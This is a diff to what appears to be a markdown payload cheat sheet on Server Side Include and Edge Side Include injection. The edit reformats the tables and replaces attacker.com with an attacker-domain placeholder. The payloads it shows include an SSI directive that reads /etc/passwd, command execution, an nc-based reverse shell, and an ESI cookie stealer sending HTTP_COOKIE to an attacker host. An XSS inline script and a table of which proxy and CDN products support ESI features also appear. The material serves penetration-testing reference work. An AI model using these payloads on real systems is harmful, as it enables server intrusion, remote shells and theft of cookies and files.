@@ -25,15 +25,15 @@ SSI Injection occurs when an attacker can input Server Side Include directives i
 
 SSI format: `<!--#directive param="value" -->`
 
-| Description             | Payload                                  |
-| ----------------------- | ---------------------------------------- |
-| Print the date          | `<!--#echo var="DATE_LOCAL" -->`         |
-| Print the document name | `<!--#echo var="DOCUMENT_NAME" -->`      |
-| Print all the variables | `<!--#printenv -->`                      |
-| Setting variables       | `<!--#set var="name" value="Rich" -->`   |
-| Include a file          | `<!--#include file="/etc/passwd" -->`    |
-| Include a file          | `<!--#include virtual="/index.html" -->` |
-| Execute commands        | `<!--#exec cmd="ls" -->`                 |
+| Description             | Payload                                                                               |
+| ----------------------- | ------------------------------------------------------------------------------------- |
+| Print the date          | `<!--#echo var="DATE_LOCAL" -->`                                                      |
+| Print the document name | `<!--#echo var="DOCUMENT_NAME" -->`                                                   |
+| Print all the variables | `<!--#printenv -->`                                                                   |
+| Setting variables       | `<!--#set var="name" value="Rich" -->`                                                |
+| Include a file          | `<!--#include file="/etc/passwd" -->`                                                 |
+| Include a file          | `<!--#include virtual="/index.html" -->`                                              |
+| Execute commands        | `<!--#exec cmd="ls" -->`                                                              |
 | Reverse shell           | `<!--#exec cmd="mkfifo /tmp/f;nc IP PORT 0</tmp/f\|/bin/bash 1>/tmp/f;rm /tmp/f" -->` |
 
 ## Edge Side Inclusion
@@ -46,24 +46,24 @@ Some surrogates will require ESI handling to be signaled in the Surrogate-Contro
 Surrogate-Control: content="ESI/1.0"
 ```
 
-| Description             | Payload                                  |
-| ----------------------- | ---------------------------------------- |
-| Blind detection         | `<esi:include src=http://attacker.com>`  |
-| XSS                     | `<esi:include src=http://attacker.com/XSSPAYLOAD.html>` |
-| Cookie stealer          | `<esi:include src=http://attacker.com/?cookie_stealer.php?=$(HTTP_COOKIE)>` |
-| Include a file          | `<esi:include src="supersecret.txt">` |
-| Display debug info      | `<esi:debug/>` |
-| Add header              | `<!--esi $add_header('Location','http://attacker.com') -->` |
-| Inline fragment         | `<esi:inline name="/attack.html" fetchable="yes"><script>prompt('XSS')</script></esi:inline>` |
+| Description        | Payload                                                                                       |
+| ------------------ | --------------------------------------------------------------------------------------------- |
+| Blind detection    | `<esi:include src=http://[ATTACKER.DOMAIN.TLD]>`                                              |
+| XSS                | `<esi:include src=http://[ATTACKER.DOMAIN.TLD]/XSSPAYLOAD.html>`                              |
+| Cookie stealer     | `<esi:include src=http://[ATTACKER.DOMAIN.TLD]/?cookie_stealer.php?=$(HTTP_COOKIE)>`          |
+| Include a file     | `<esi:include src="supersecret.txt">`                                                         |
+| Display debug info | `<esi:debug/>`                                                                                |
+| Add header         | `<!--esi $add_header('Location','http://[ATTACKER.DOMAIN.TLD]') -->`                          |
+| Inline fragment    | `<esi:inline name="/attack.html" fetchable="yes"><script>prompt('XSS')</script></esi:inline>` |
 
-| Software | Includes | Vars | Cookies | Upstream Headers Required | Host Whitelist |
-| -------- | -------- | ---- | ------- | ------------------------- | -------------- |
-| Squid3   | Yes      | Yes  | Yes     | Yes                       | No             |
-| Varnish Cache | Yes | No   | No      | Yes                       | Yes            |
-| Fastly   | Yes      | No   | No      | No                        | Yes            |
-| Akamai ESI Test Server (ETS) | Yes | Yes | Yes | No              | No             |
-| NodeJS' esi | Yes   | Yes  | Yes     | No                        | No             |
-| NodeJS' nodesi | Yes | No  | No      | No                        | Optional       |
+| Software                     |  Includes | Vars |  Cookies | Upstream Headers Required | Host Whitelist |
+| ---------------------------- | --------- | ---- | -------- | ------------------------- | -------------- |
+| Squid3                       | Yes       | Yes  | Yes      | Yes                       | No             |
+| Varnish Cache                | Yes       | No   | No       | Yes                       | Yes            |
+| Fastly                       | Yes       | No   | No       | No                        | Yes            |
+| Akamai ESI Test Server (ETS) | Yes       | Yes  | Yes      | No                        | No             |
+| NodeJS' esi                  | Yes       | Yes  | Yes      | No                        | No             |
+| NodeJS' nodesi               | Yes       | No   | No       | No                        | Optional       |
 
 ## References
 
